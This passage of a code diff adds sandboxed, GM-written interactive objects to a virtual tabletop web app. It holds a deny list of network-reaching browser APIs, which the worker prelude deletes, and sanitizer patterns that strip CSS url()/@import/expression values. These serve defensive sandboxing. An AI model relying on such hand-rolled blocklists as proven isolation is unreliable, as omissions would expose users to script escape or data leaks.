@@ -2163,6 +2163,29 @@ body.mob .ctray .cbody{flex-wrap:wrap}
 body.mob .ctray .chand{flex-basis:100%;order:3}
 @media (pointer:coarse){.ctray .ctop .icon-btn,.ctray .ctab{min-width:44px;min-height:44px}}
 @media (prefers-reduced-motion:reduce){.ctray .chand .hcard,.cfloat{transition:none}}
+/* interactive objects: the tray above the cards, the close-up window (a bottom sheet on phones), the GM panel */
+.otray{max-width:min(420px,calc(100vw - 92px))}
+.otray .otag{font-size:12px;color:var(--muted);padding:2px 8px;border-radius:999px;background:var(--panel2,rgba(127,127,127,.15))}
+.olist{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:4px;max-height:40vh;overflow:auto}
+.orow{display:flex;align-items:center;gap:6px}
+.orow .btn{flex:none;white-space:nowrap}
+.orow .otag{font-size:12px;color:var(--muted);padding:0 6px}
+.orow .oname{display:flex;align-items:center;gap:8px;border:0;background:transparent;color:var(--text);font:inherit;padding:4px 6px;border-radius:8px;cursor:pointer;min-height:36px;flex:1 1 auto;text-align:left;min-width:0}
+.orow .oname:hover{background:var(--panel2,rgba(127,127,127,.15))}
+.opic{width:32px;height:32px;display:grid;place-items:center;flex:none}.opic img{max-width:32px;max-height:32px}.opic svg{width:22px;height:22px}
+.objwin{position:fixed;z-index:30;width:320px;max-width:calc(100vw - 16px);max-height:80vh;overflow:auto;background:var(--panel);color:var(--text);border-radius:12px;box-shadow:var(--shadow);padding:8px 12px 12px;display:flex;flex-direction:column;gap:8px}
+.objwin.objgm{width:420px}
+.objhead{display:flex;align-items:center;gap:8px;cursor:move;touch-action:none}
+.objttl{font-size:16px;margin:0;flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.objdesc{margin:0;color:var(--muted);font-size:14px}.objdesc:empty{display:none}
+.objacts{display:flex;gap:6px;flex-wrap:wrap;align-items:center}
+.objframe{width:100%;height:120px;border:0;border-radius:8px;background:var(--panel2,rgba(127,127,127,.08));display:block}
+.objsub{font-size:13px;margin:6px 0 0;color:var(--muted)}
+.olog{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:4px;font-size:13px}
+.olrow{display:flex;gap:6px;align-items:center;justify-content:space-between}.olrow .oltxt{min-width:0}
+@media (max-width:760px){.objwin,.objwin.objgm{left:0!important;right:0;top:auto!important;bottom:0;width:auto;max-width:none;max-height:70vh;border-radius:14px 14px 0 0;padding-bottom:calc(12px + var(--sab,env(safe-area-inset-bottom,0px)))}.objhead{cursor:default}}
+body.mob .otray{bottom:calc(var(--sheet-h,160px) + 64px)}
+@media (pointer:coarse){.otray .icon-btn,.orow .btn,.orow .oname,.objwin .btn,.objwin .icon-btn{min-height:44px;min-width:44px}}
 /* the camp: a full-screen stage over the map, with the Edit set drawer on the right (a bottom sheet on phones) */
 .campview{position:fixed;inset:0;z-index:3;background:#0b0a09;display:flex;flex-direction:column}
 .campview[hidden]{display:none}
@@ -3364,7 +3387,7 @@ function putShape(id, data) {
     if (!data.sc && S.scene && S.scene !== 'main') data = { ...data, sc: S.scene };
     if (data.gm === undefined && data.t !== 'wall' && data.t !== 'light' && typeof gmLayer !== 'undefined' && gmLayer && isHost()) data = { ...data, gm: true };
   }
-  S.shapes.set(id, data); reorder(); requestDraw();
+  S.shapes.set(id, data); reorder(); requestDraw(); if (data.t === 'token' || data.t === 'object') objMapSoon();
   if (shared()) { const w = db.doc(lobbyPath() + '/shapes/' + id).set(data); w.catch(writeErr); return w; } else saveLocalShapes();
   return null;
 }
@@ -3386,7 +3409,7 @@ function addLog(entry, id) {
     if (S.log.length >= LOG_MAX && S.log[0]) db.doc(lobbyPath() + '/log/' + S.log[0].id).delete().catch(() => {});
     return w;
   } else if (!db) {
-    S.log.push({ id: id || newId(), ...doc }); campSay(doc, false);
+    S.log.push({ id: id || newId(), ...doc }); campSay(doc, false); objOnLog(doc);
     if (S.log.length > LOG_MAX) S.log.shift();
     renderLog();
   }
@@ -3682,6 +3705,7 @@ async function enterLobby(code) {
     const was = new Map(S.log.map(m => [m.id, m]));
     S.log = s.docs.map(d => ({ id: d.id, ...d.data() })).reverse();
     if (!boot && CV.stage) for (const m of S.log) if (!was.has(m.id)) campSay(m, false);
+    if (!boot) for (const m of S.log) if (!was.has(m.id)) objOnLog(m);
     // someone revealed a hidden roll: everyone sees it land, effects included
     for (const m of S.log) { const old = was.get(m.id); if (old && old.hidden && m.revealed && m.uid !== S.uid) { toast(` revealed a hidden roll: ${Math.trunc(Number(m.total)) || 0}`); if (m.crit && (m.crit.k === 'success' || m.crit.k === 'failure')) { if (m.crit.k === 'success') soundCritSuccess(); else soundCritFailure(); const A = rollArea(); addEffect(m.crit.k, [{ x: (A.x0 + A.x1) / 2, y: (A.y0 + A.y1) / 2 }]); } } }
     renderLog(); renderChatBar();
@@ -3702,7 +3726,7 @@ async function enterLobby(code) {
     const m = new Map(); s.docs.forEach(d => m.set(d.id, d.data()));
     for (const [id, d] of shapePend) m.set(id, S.shapes.get(id) || d);
     const old = S.shapes; S.shapes = m; if (S.selIds) for (const id of [...S.selIds]) if (!m.has(id)) S.selIds.delete(id); if (S.sel && !m.has(S.sel)) S.sel = [...(S.selIds || [])][0] || null;
-    reorder(); requestDraw(); folDiff(old, m);
+    reorder(); requestDraw(); folDiff(old, m); objMapSoon();
     // board cards changed (added, gone or moved by a late write): the cards writer checks nothing is in two places
     const csig = mm => [...mm].filter(([, d]) => d.t === 'card').map(([i, d]) => i + d.card).sort().join();
     if ((cardsWriterHere() || CARDS_DEV) && csig(old) !== csig(m)) { cardsHeal(); cardsCheckSoon(); }
@@ -5215,6 +5239,8 @@ function validShape(s) {
   // a wall is one segment, or (plain walls and glass, from map imports) a run of connected points in one row
   if (s.t === 'wall') return Array.isArray(s.a) && s.a.length >= 4 && s.a.length % 2 === 0 && (s.a.length === 4 || (s.a.length <= WALL_PTS * 2 && s.wk !== 'door')) && s.a.every(fin);
   if (s.t === 'light') return fin(s.x) && fin(s.y) && fin(s.r) && s.r > 0 && s.r <= 60;
+  // an interactive object's piece; the object itself is the doc objects/<oid>
+  if (s.t === 'object') return fin(s.x) && fin(s.y) && typeof s.oid === 'string' && s.oid.length <= 40 && (s.sz === undefined || (fin(s.sz) && s.sz >= 8 && s.sz <= 400));
   return false;
 }
 const colorOf = c => c === 'ink' ? T.ink : (isHex(c) ? c : T.ink);
@@ -5476,6 +5502,7 @@ function drawShape(s, alpha) {
     ctx.font = `600 13px ${FONT.b}`; ctx.fillStyle = T.ink; ctx.textBaseline = 'top'; ctx.fillText(clampStr(s.name, 24), s.x, s.y + s.r + 4);
   } else if (s.t === 'note') { drawBoardNote(s);
   } else if (s.t === 'wall' || s.t === 'light') { drawBuilderShape(s);
+  } else if (s.t === 'object') { drawBoardObject(s);
   } else if (s.t === 'card') { drawBoardCard(s);
   } else if (s.t === 'text') {
     ctx.font = `500 ${s.size}px ${CANVAS_FONT}`; ctx.textBaseline = 'top';
@@ -5491,6 +5518,7 @@ function bbox(s) {
   }
   if (s.t === 'note') return { x: s.x - 22, y: s.y - 26, w: 44, h: 70 };
   if (s.t === 'card') { const [w, h] = cardWH(s); return { x: s.x - w / 2, y: s.y - h / 2, w, h }; }
+  if (s.t === 'object') { const z = objSz(s); return { x: s.x - z / 2, y: s.y - z / 2, w: z, h: z }; }
   if (s.t === 'light') return { x: s.x - 16, y: s.y - 16, w: 32, h: 32 };
   if (s.t === 'pen') {
     let x0 = Infinity, y0 = Infinity, x1 = -Infinity, y1 = -Infinity;
@@ -5515,6 +5543,7 @@ function hit(s, p, extra) {
   if (!validShape(s)) return false;
   const tol = s.w / 2 + extra;
   if (s.t === 'card') { const [w, h] = cardWH(s); return Math.abs(p.x - s.x) <= w / 2 + extra && Math.abs(p.y - s.y) <= h / 2 + extra; }
+  if (s.t === 'object') return objHit(s, p, extra);
   if (s.t === 'pen') {
     const q = s.pts; if (q.length === 2) return Math.hypot(p.x - q[0], p.y - q[1]) <= tol;
     for (let i = 0; i < q.length - 2; i += 2) if (segDist(p.x, p.y, q[i], q[i + 1], q[i + 2], q[i + 3]) <= tol) return true;
@@ -5551,7 +5580,7 @@ function topHit(p, extra) {
 function translated(s, dx, dy) {
   if (s.t === 'pen') return { ...s, pts: s.pts.map((v, i) => r1(v + (i % 2 ? dy : dx))) };
   if (s.t === 'token') { const { mv, ...r } = s; return { ...r, x: r1(s.x + dx), y: r1(s.y + dy) }; }
-  if (s.t === 'text' || s.t === 'note' || s.t === 'light' || s.t === 'card') return { ...s, x: r1(s.x + dx), y: r1(s.y + dy) };
+  if (s.t === 'text' || s.t === 'note' || s.t === 'light' || s.t === 'card' || s.t === 'object') return { ...s, x: r1(s.x + dx), y: r1(s.y + dy) };
   return { ...s, a: s.a.map((v, i) => r1(v + (i % 2 ? dy : dx))) };
 }
 
@@ -5751,12 +5780,14 @@ function mayTouch(s) {
   if (s.t === 'token') { if (s.pu && s.pu === meId()) return true; const e = s.ent && ENTS.get(s.ent); return e ? e.owner === meId() : s.uid === meId(); }
   if (s.t === 'wall' || s.t === 'light' || s.t === 'note') return false;
   if (s.t === 'card') return s.owner === meId();
+  // an object's piece: whoever put it down moves it, unless the GM locked it
+  if (s.t === 'object') { const o = OBJS.get(s.oid); return !!o && !o.lock && s.uid === meId(); }
   return !!s.uid && (s.uid === (S.uid || 'local') || s.uid === meId());
 }
 const touchable = ids => ids.filter(id => mayTouch(S.shapes.get(id)));
 function eraseAt(p) {
   const id = topHit(p, 10 / V.z);
-  if (id && mayTouch(S.shapes.get(id)) && S.shapes.get(id).t !== 'card') { const shape = S.shapes.get(id); act.items.push({ id, shape }); removeShape(id); }
+  if (id && mayTouch(S.shapes.get(id)) && !['card', 'object'].includes(S.shapes.get(id).t)) { const shape = S.shapes.get(id); act.items.push({ id, shape }); removeShape(id); }
 }
 /* ---------------- selection: click, rectangle or lasso; grouped tokens come along together ---------------- */
 S.selIds = new Set();
@@ -5879,6 +5910,7 @@ cv.addEventListener('contextmenu', e => {
 // the menu of what's on the board at a spot: a right-click, or a long press on a touch screen
 function boardMenuAt(cx, cy, id) {
   if (id && S.shapes.get(id).t === 'card') cardBoardMenu(id, cx, cy);
+  else if (id && S.shapes.get(id).t === 'object') objBoardMenu(id, cx, cy);
   else if (id && S.shapes.get(id).t === 'token') openTokMenu(id, cx, cy);
   else if (id) {
     const s = S.shapes.get(id), mine = mayTouch(s), drawing = ['pen', 'line', 'arrow', 'rect', 'ellipse'].includes(s.t);
@@ -6109,6 +6141,7 @@ function boardOpenAt(cx, cy) {
   const id = topHit(toWorld(cx, cy), 4 / V.z), s = id && S.shapes.get(id);
   if (s && s.t === 'text' && mayTouch(s)) openTextEditor(null, id);
   else if (s && s.t === 'card' && mayTouch(s)) cardTurn(id);
+  else if (s && s.t === 'object') objOpen(s.oid);
   else if (s && s.t === 'token' && s.ent) openEnt(s.ent);
   else if (s && s.t === 'note') openBoardNote(s);
   else return false;
@@ -7333,8 +7366,8 @@ function paintRail() {
 }
 /* ---------------- clearing the board: the GM picks what goes, scene by scene ---------------- */
 const isPlayerTok = s => s.t === 'token' && (!!s.pu || (ENTS.get(s.ent) || {}).kind === 'char');
-const shapeCat = s => s.t === 'card' ? 'cards' : s.t === 'wall' ? 'walls' : s.t === 'light' ? 'lights' : s.t === 'note' ? 'notes' : s.t === 'text' ? 'text' : s.t === 'token' ? (isPlayerTok(s) ? 'ptokens' : 'tokens') : 'drawings';
-const CLEAR_CATS = [['drawings', 'Drawings', 'Pen strokes, lines, arrows and shapes'], ['text', 'Text', 'Words written on the board'], ['tokens', 'Enemy and NPC tokens', 'Every token that isn\'t a player character'], ['ptokens', 'Player tokens', 'The players\' character tokens'], ['walls', 'Walls and doors', 'From the scene builder'], ['lights', 'Light sources', 'From the scene builder'], ['notes', 'Notes on the board', 'Pinned notes; the notes themselves stay in the Notes'], ['fog', 'Fog of war', 'Everything revealed or hidden goes back to fully covered']];
+const shapeCat = s => s.t === 'card' ? 'cards' : s.t === 'object' ? 'objects' : s.t === 'wall' ? 'walls' : s.t === 'light' ? 'lights' : s.t === 'note' ? 'notes' : s.t === 'text' ? 'text' : s.t === 'token' ? (isPlayerTok(s) ? 'ptokens' : 'tokens') : 'drawings';
+const CLEAR_CATS = [['drawings', 'Drawings', 'Pen strokes, lines, arrows and shapes'], ['text', 'Text', 'Words written on the board'], ['tokens', 'Enemy and NPC tokens', 'Every token that isn\'t a player character'], ['ptokens', 'Player tokens', 'The players\' character tokens'], ['walls', 'Walls and doors', 'From the scene builder'], ['lights', 'Light sources', 'From the scene builder'], ['notes', 'Notes on the board', 'Pinned notes; the notes themselves stay in the Notes'], ['objects', 'Objects on the board', 'They go back to whoever holds them'], ['fog', 'Fog of war', 'Everything revealed or hidden goes back to fully covered']];
 function clearBoard() {
   if (!isHost()) { toast('Only the lobby owner can clear the board.'); return; }
   $('#clearDlg')?.remove();
@@ -7505,7 +7538,7 @@ async function tableData(opts) {
     system: S.rules.sys, rules: S.rules,
     background: S.bg ? { ...S.bg, image: bgSrc || null } : null,
     players, rollLog: S.log, board: [...S.shapes].map(([id, s]) => ({ id, ...s })),
-    scenes: { scene: S.live || 'main', scenes: S.scenes }, fog: FOG, randomTables: TABLES, handouts: [...HAND.values()], encounters: [...ENCS.values()], campsites: [...CAMPSITES.values()], cards: [...CARDS].map(([id, p]) => ({ ...p, id })), decks: deckExport(),
+    scenes: { scene: S.live || 'main', scenes: S.scenes }, fog: FOG, randomTables: TABLES, handouts: [...HAND.values()], encounters: [...ENCS.values()], campsites: [...CAMPSITES.values()], cards: [...CARDS].map(([id, p]) => ({ ...p, id })), decks: deckExport(), ...(await objExport()),
     sheets: [...ENTS.values()].map(e => ({ id: e.id, kind: e.kind, sys: e.sys, owner: e.owner, name: e.name, shared: e.shared, linked: e.linked !== false, data: e.data, ...(e.img ? { img: e.img, imgT: e.imgT } : {}) })),
     // the players people pick, their roles, and who had which (the same accounts get their player back after a restore)
     tablePlayers: S.plist, roles: S.roles, claims: S.claims,
@@ -7634,6 +7667,7 @@ async function restoreTable() {
   }
   // the card designs come back with the cards or not at all (decks and their designs belong together)
   if (Array.isArray(o.decks) && (cardsBack || !Array.isArray(o.cards))) await deckRestore(o.decks);
+  await objRestore(o);
   // no clear yes (no GM, a give-up, a cancel): the piles may still change to the backup's, so every card keeps or gets
   // its board place (one id per card, no doubles) and the writer's heal takes off each one its pile holds once they settle
   const keepCard = s => s && s.t === 'card' && !cardsBack;
@@ -9426,7 +9460,7 @@ function renderWin(winId) {
     const on = k => kindOn(sys, k);
     // conditions sit right under the sheet's header, where they're seen before rolling
     const withConds = list => { const [head, ...rest] = list; return [head, conditionsBox(), ...rest]; };
-    if (r.kind === 'char') nodes = [portraitBox(), ...withConds((SHEETS[sys] || SHEETS.generic).build()), classesBox(), on('origin') && originsBox(), on('feat') && embedBox('feats'), on('spell') && embedBox('spells'), inventoryBox()];
+    if (r.kind === 'char') nodes = [portraitBox(), ...withConds((SHEETS[sys] || SHEETS.generic).build()), classesBox(), on('origin') && originsBox(), on('feat') && embedBox('feats'), on('spell') && embedBox('spells'), inventoryBox(), objSheetBox()];
     else if (r.kind === 'npc') nodes = [portraitBox(), ...withConds((NPCS[sys] || NPCS.generic)()), on('feat') && embedBox('feats'), on('spell') && embedBox('spells'), inventoryBox()];
     else if (r.kind === 'item') nodes = buildItem();
     else if (r.kind === 'spell') nodes = buildSpell();
@@ -13476,6 +13510,7 @@ function applyScenes(live, scenes) {
 function setView(id) {
   if (id !== S.scene) {
     S.scene = id; clearSel(); clearMeasure(); reorder(); requestDraw(); setPresence({ sc: id, d: null });
+    if (isHost()) objFeed('scene', { scene: clampStr((S.scenes.find(x => x.id === id) || {}).name || '', 40) });
     if (followOn()) followTurn(true);
     if (S.live && id !== S.live) stashLoad(id);
   }
@@ -19882,7 +19917,7 @@ function sanitizeHandout(id, d) {
   return { id, title: clampStr(d.title || 'Handout', 60), text: String(d.text || '').slice(0, 4000), img, to: d.to === 'all' ? 'all' : (Array.isArray(d.to) ? d.to.filter(x => typeof x === 'string').slice(0, 30) : []), by: String(d.by || ''), ts: fin(d.ts) ? d.ts : 0 };
 }
 function subscribeHandouts() {
-  subscribeEncounters(); subscribeCards(); subscribeCampsites(); subscribeCampFolk();
+  subscribeEncounters(); subscribeCards(); subscribeCampsites(); subscribeCampFolk(); subscribeObjects();
   HAND.clear();
   if (!shared()) return;
   let first = true;
@@ -20018,7 +20053,7 @@ function mdHtml(src) {
   return out.join('');
 }
 // where a note or message first came from, said small and grey
-const creditText = f => !f ? '' : f.t === 'loot' ? 'loot from the GM' : f.t === 'cards' ? 'from the cards' : f.t === 'lvl' ? 'levelled up' : f.t === 'notes' ? `from ${f.n || 'someone'}'s notes` : f.t === 'dm' ? 'from the GM' : f.t === 'board' ? 'from a note on the board' : f.t === 'roll' ? `${f.n || 'someone'}'s roll` : `from the chat${f.n ? ` (${f.n})` : ''}`;
+const creditText = f => !f ? '' : f.t === 'obj' ? `from ${f.n || 'an object'}` : f.t === 'loot' ? 'loot from the GM' : f.t === 'cards' ? 'from the cards' : f.t === 'lvl' ? 'levelled up' : f.t === 'notes' ? `from ${f.n || 'someone'}'s notes` : f.t === 'dm' ? 'from the GM' : f.t === 'board' ? 'from a note on the board' : f.t === 'roll' ? `${f.n || 'someone'}'s roll` : `from the chat${f.n ? ` (${f.n})` : ''}`;
 const NOTE_DND = 'application/x-critter-note', NOTE_MOVE = 'application/x-critter-noteid';
 
 /* ---------------- shops, the party purse and loot: money per system; lobby docs state/shop and state/purse ---------------- */
@@ -20362,7 +20397,7 @@ async function gmRun(q, kind, data, from, cancel, skip, tok) {
   // our copy of the sheet must be at least as new as the one it was asked with
   const mine = typeof data.ent === 'string' && ENTS.get(data.ent);
   if (mine && fin(data.ts) && data.ts > (mine.ts || 0)) return { retry: 1 };
-  let r; try { r = fn(data, from, q) || { ok: true, msg: '' }; } catch (e) { console.error(e); return GM_FAIL; }
+  let r; try { r = (await fn(data, from, q)) || { ok: true, msg: '' }; } catch (e) { console.error(e); return GM_FAIL; }
   let a = { ok: !!r.ok, msg: r.msg || '' };
   const dw = r.ok ? gmDone(q, a) : null;   // goes in the same write batch as the handler's writes
   const bad = (await Promise.allSettled([...(r.w || []), dw].filter(Boolean))).some(x => x.status === 'rejected');
@@ -22324,6 +22359,977 @@ function openDoodle(n, key, afterId) {
   ov.append(card); document.body.append(ov); ov.tabIndex = -1; ov.focus();
 }
 
+/* ---------------- interactive objects: GM-written code in a sandbox; lobby docs objects/<id>, assets/<hash> ---------------- */
+// The GM's code never runs in this page. Each object gets an iframe (srcdoc, sandbox="allow-scripts", never
+// allow-same-origin: an opaque origin with no storage and no access to this page) whose CSP allows no network; inside it
+// a Worker runs the code, so the frame's own small script can cut off a loop or a flood by ending the Worker. Calls go in
+// and out as JSON over postMessage; this page checks the sender window, the message shape and the rate.
+// The brain (onEvent) runs only on the writer (the card piles' rule: the GM's table tab); every viewer runs render() for
+// its own close-up. Players' clicks reach the writer through askGM ('obj'), with a request id.
+const OBJ_CODE_MAX = 60000, OBJ_STATE_MAX = 32000, OBJ_CALL_MS = 250, OBJ_HOST_MS = 1500, OBJ_EV_MIN = 60, OBJ_IMG_MAX = 1.4e6;
+const OBJ_EARS = ['chat', 'roll', 'enter', 'leave', 'near', 'scene'];
+const OBJ_DOS = ['chat', 'whisper', 'roll', 'heal', 'damage', 'cond'];
+let OBJS = new Map();                 // id -> instance doc { code, state, holder, place, label, desc, acts, ears, img, imgs, lock, stop, v, ts }
+const OPEND = new Map();              // id -> a write waiting or on its way
+let OBJSTOP = false, objsReady = false;
+const OBJLOG = [];                    // the writer's log of what objects did, newest last, each with an undo
+const OBUD = new Map();               // id -> { t: [event times], miss: timeouts in a row }
+const OSEC = new Map();               // id -> secret state (the writer's cache)
+const OBJ_DEV = /[?&]objsdev=1(&|$)/.test(location.search) || lsGet('tt.objsdev', 0) === 1;   // opt-in only
+const OT = { open: !lsGet('tt.objs.shut', false) };
+const objId = id => typeof id === 'string' && /^[A-Za-z0-9_-]{1,40}$/.test(id);
+const objHash = h => typeof h === 'string' && /^[a-f0-9]{32}$/.test(h);
+const jsonSize = v => { try { return JSON.stringify(v === undefined ? null : v).length; } catch { return Infinity; } };
+const objJson = v => { try { return v === undefined ? null : JSON.parse(JSON.stringify(v)); } catch { return null; } };
+const objWriterHere = () => !shared() || (amGM() && gmView([]).w === myPeer());
+const objNoWriter = () => shared() && !gmPeer();
+function cleanPlace(p) {
+  if (!p || typeof p !== 'object') return { k: 'tray' };
+  if (p.k === 'map' && objId(p.sid)) return { k: 'map', sid: p.sid };
+  if (p.k === 'sheet' && typeof p.ent === 'string' && /^[A-Za-z0-9_-]{1,60}$/.test(p.ent)) return { k: 'sheet', ent: p.ent };
+  return { k: 'tray' };
+}
+// an instance doc as it came from the lobby: anyone with the code can write it, so every field is checked
+function cleanObj(d) {
+  if (!d || typeof d !== 'object' || typeof d.code !== 'string' || d.code.length > OBJ_CODE_MAX) return null;
+  const imgs = {};
+  if (d.imgs && typeof d.imgs === 'object') for (const [k, h] of Object.entries(d.imgs).slice(0, 16)) if (typeof k === 'string' && k.length <= 24 && objHash(h)) imgs[k] = h;
+  return {
+    code: d.code, state: jsonSize(d.state) <= OBJ_STATE_MAX ? objJson(d.state) : null,
+    holder: typeof d.holder === 'string' ? d.holder.slice(0, 60) : '', place: cleanPlace(d.place),
+    templateId: typeof d.templateId === 'string' ? d.templateId.slice(0, 40) : '',
+    label: clampStr(typeof d.label === 'string' && d.label.trim() ? d.label : 'An object', 40), desc: clampStr(typeof d.desc === 'string' ? d.desc : '', 300),
+    acts: (Array.isArray(d.acts) ? d.acts : []).filter(a => typeof a === 'string' && a.trim()).slice(0, 8).map(a => clampStr(a, 24)),
+    ears: (Array.isArray(d.ears) ? d.ears : []).filter(e => OBJ_EARS.includes(e)),
+    img: typeof d.img === 'string' ? d.img.slice(0, 24) : '', imgs, lock: d.lock === true, stop: d.stop === true,
+    v: fin(d.v) ? d.v : 0, ts: fin(d.ts) ? d.ts : 0,
+  };
+}
+
+/* --- the sandbox --- */
+// runs inside the frame, as the frame's only script (it is turned into text with toString)
+function objBoot(MS) {
+  const P = parent; let w = null, code = '', pre = '', url = '', seq = 0, born = 0, burst = 0, burstT = 0, view = false;
+  const pend = new Map(), send = m => P.postMessage(m, '*');
+  const kill = why => { if (w) { w.terminate(); w = null; } for (const [id, p] of pend) { clearTimeout(p.t); send({ t: 'res', id, err: why }); } pend.clear(); };
+  const start = () => {
+    if (w) return;
+    const src = pre + '\n' + code + '\n;__objReady();';
+    try { url = url || URL.createObjectURL(new Blob([src], { type: 'text/javascript' })); w = new Worker(url); }
+    catch { w = new Worker('data:text/javascript;charset=utf-8,' + encodeURIComponent(src)); }
+    born = Date.now();
+    w.onmessage = e => {
+      // more than 100 messages in a second: the code floods, so it stops here
+      const now = Date.now(); if (now - burstT > 1000) { burstT = now; burst = 0; } if (++burst > 100) { kill('flood'); return; }
+      const m = e.data; if (!m || typeof m !== 'object' || typeof m.id !== 'number') return;
+      const p = pend.get(m.id); if (!p) return; pend.delete(m.id); clearTimeout(p.t);
+      let v = null; try { v = JSON.parse(JSON.stringify(m.v === undefined ? null : m.v)); } catch { send({ t: 'res', id: m.id, err: 'not JSON' }); return; }
+      if (view && p.op === 'render' && m.ok) show(String(v || ''));
+      send({ t: 'res', id: m.id, ok: !!m.ok, v, err: m.ok ? undefined : String(m.err || 'error').slice(0, 200) });
+    };
+    w.onerror = e => { e.preventDefault(); kill('error: ' + String(e.message || '').slice(0, 160)); };
+  };
+  // what render() returns, kept to plain markup: no scripts, no links, no forms, no frames, no outside pictures
+  const TAGS = new Set('div span p b i em strong u s small sub sup br hr h1 h2 h3 h4 h5 h6 ul ol li dl dt dd table thead tbody tfoot tr td th caption img button label section header footer figure figcaption progress meter code pre blockquote mark abbr time details summary'.split(' '));
+  const ATTRS = new Set('class style title alt role width height colspan rowspan value max min open aria-label aria-hidden aria-pressed aria-expanded aria-describedby aria-live data-act'.split(' '));
+  const clean = n => {
+    for (const c of [...n.childNodes]) {
+      if (c.nodeType === 3) continue;
+      if (c.nodeType !== 1 || !TAGS.has(c.localName)) { c.remove(); continue; }
+      for (const a of [...c.attributes]) {
+        const k = a.name.toLowerCase();
+        if (k === 'src' && c.localName === 'img' && /^data:image\/(png|jpeg|gif|webp);base64,[a-z0-9+/=\s]*$/i.test(a.value)) continue;
+        if (!ATTRS.has(k) || (k === 'style' && /url\s*\(|expression|@import|image-set/i.test(a.value))) c.removeAttribute(a.name);
+      }
+      if (c.localName === 'button') c.type = 'button';
+      clean(c);
+    }
+  };
+  const box = document.getElementById('v');
+  const show = html => {
+    const t = document.createElement('template'); t.innerHTML = html.slice(0, 200000); clean(t.content);
+    box.replaceChildren(t.content);
+    send({ t: 'size', h: Math.ceil(document.documentElement.scrollHeight) });
+  };
+  let lastAct = 0;
+  document.addEventListener('click', e => {
+    const b = e.target.closest && e.target.closest('[data-act]'); if (!b) return;
+    const now = Date.now(); if (now - lastAct < 300) return; lastAct = now;
+    send({ t: 'act', a: String(b.getAttribute('data-act')).slice(0, 24) });
+  });
+  addEventListener('message', e => {
+    if (e.source !== P) return; const m = e.data; if (!m || typeof m !== 'object') return;
+    if (m.t === 'init' && !code) {
+      code = String(m.code || ' ').slice(0, 60000) || ' '; pre = String(m.pre || ''); view = !!m.view;
+      document.documentElement.style.color = /^[#a-z0-9(),.\s%]{1,60}$/i.test(m.ink || '') ? m.ink : '';
+      document.documentElement.classList.toggle('rm', !!m.rm); document.documentElement.classList.toggle('hc', !!m.hc);
+      return;
+    }
+    if (m.t === 'call' && code && typeof m.id === 'number' && typeof m.op === 'string') {
+      try { start(); } catch { send({ t: 'res', id: m.id, err: 'no worker' }); return; }
+      // a worker just started gets longer: its code loads first
+      const ms = Date.now() - born < 50 ? MS * 4 : MS;
+      pend.set(m.id, { op: m.op, t: setTimeout(() => kill('time'), ms) });
+      w.postMessage({ id: m.id, op: m.op, a: m.a });
+    }
+  });
+  send({ t: 'ready' });
+}
+// runs first in the worker, before the GM's code: takes away what could reach out, then answers the frame's calls
+const OBJ_PRELUDE = `"use strict";
+const __objPost = self.postMessage.bind(self), __objOn = self.addEventListener.bind(self);
+(() => {
+  const gone = ['fetch', 'XMLHttpRequest', 'WebSocket', 'EventSource', 'importScripts', 'Worker', 'SharedWorker', 'indexedDB', 'caches',
+    'BroadcastChannel', 'WebTransport', 'RTCPeerConnection', 'Request', 'FileReaderSync', 'postMessage', 'close', 'onmessage', 'addEventListener', 'MessageChannel'];
+  for (const k of gone) {
+    for (let o = self; o; o = Object.getPrototypeOf(o)) { try { delete o[k]; } catch {} }
+    try { Object.defineProperty(self, k, { value: undefined, writable: false, configurable: false }); } catch {}
+  }
+  try { Object.defineProperty(self, 'navigator', { value: undefined, configurable: false }); } catch {}
+})();
+let __objDef = null;
+function object(d) { if (__objDef) throw new Error('object() was called twice'); if (!d || typeof d !== 'object') throw new Error('object() needs a description'); __objDef = d; }
+function __objReady() {
+  const J = v => v === undefined ? null : JSON.parse(JSON.stringify(v));
+  const str = (v, n) => typeof v === 'string' ? v.slice(0, n) : v == null ? '' : String(v).slice(0, n);
+  const val = (f, s) => typeof f === 'function' ? f(s) : f;
+  const meta = s => { const d = __objDef; const a = val(d.actions, s); return { label: str(val(d.label, s), 40), desc: str(val(d.describe, s), 300),
+    acts: Array.isArray(a) ? a.filter(x => typeof x === 'string').slice(0, 8).map(x => x.slice(0, 24)) : [], image: str(val(d.image, s), 24), ears: Array.isArray(d.listen) ? d.listen.filter(x => typeof x === 'string').slice(0, 8) : [] }; };
+  __objOn('message', e => {
+    const { id, op, a } = e.data || {};
+    try {
+      const d = __objDef; if (!d) throw new Error('The code never called object({ ... })');
+      let v;
+      if (op === 'meta') { const s = a && a.state != null ? J(a.state) : J(val(d.state, null) ?? {}); v = { state: s, ...meta(s) }; }
+      else if (op === 'ev') {
+        const r = typeof d.onEvent === 'function' ? d.onEvent(J(a.ev), J(a.state), J(a.secret)) : null;
+        if (r && typeof r.then === 'function') throw new Error('onEvent must answer right away (no promises)');
+        const s = r && 'state' in r ? J(r.state) : J(a.state);
+        v = { state: s, secret: r && 'secret' in r ? J(r.secret) : J(a.secret), actions: r && Array.isArray(r.actions) ? J(r.actions) : [], ...meta(s) };
+      } else if (op === 'render') v = typeof d.render === 'function' ? str(d.render(J(a.state), J(a.view)), 200000) : '';
+      else throw new Error('unknown call');
+      __objPost({ id, ok: 1, v });
+    } catch (err) { __objPost({ id, ok: 0, err: String(err && err.message || err).slice(0, 200) }); }
+  });
+}
+`;
+function objSrcdoc() {
+  const nonce = Array.from(crypto.getRandomValues(new Uint8Array(16)), b => b.toString(16).padStart(2, '0')).join('');
+  const csp = `default-src 'none'; script-src 'nonce-${nonce}'; style-src 'unsafe-inline'; img-src data: blob:; worker-src blob: data:; form-action 'none'; base-uri 'none'`;
+  return `<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="${csp}"><meta name="referrer" content="no-referrer">` +
+    `<style>html{font:15px/1.4 system-ui,sans-serif;color-scheme:light dark}body{margin:0;padding:8px;overflow-wrap:anywhere}button{font:inherit;min-height:36px;padding:4px 12px;border-radius:8px;cursor:pointer}` +
+    `img{max-width:100%}.rm *{animation:none!important;transition:none!important}</style></head><body><div id="v"></div>` +
+    `<script nonce="${nonce}">(${objBoot.toString()})(${OBJ_CALL_MS});<\/script></body></html>`;
+}
+const OFR = new Set();                // every frame this page made
+let objMsgOn = false;
+function objFrame(code, opts = {}) {
+  const f = document.createElement('iframe');
